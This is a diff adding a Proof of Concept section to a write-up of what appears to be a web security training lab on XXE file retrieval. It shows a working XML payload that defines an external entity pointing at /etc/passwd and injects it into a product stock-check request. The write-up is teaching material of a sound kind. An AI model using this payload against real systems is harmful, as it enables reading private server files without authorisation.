@@ -18,6 +18,31 @@ By defining a system entity reference &xxe; mapped to /etc/passwd, an attacker c
 6. Observe the contents of the /etc/passwd file in the response.
 
 ## <span style="color:#2b6cb0;">Proof of Concept</span>
+The request to check the stcok of a product uses a XML object:
+
+
+
+![img](images/Lab_05_XXE_File_Retrieval/2.png)
+
+
+Tha payload used is:
+
+```
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE foo [ <!ENTITY xxe SYSTEM "file:///etc/passwd"> ]>
+<stockCheck>
+	<productId>
+		&xxe;
+	</productId>
+	<storeId>
+		1
+	</storeId>
+</stockCheck>
+```
+
+
+
+![img](images/Lab_05_XXE_File_Retrieval/3.png)
 
 
 ## <span style="color:#2b6cb0;">Impact</span>
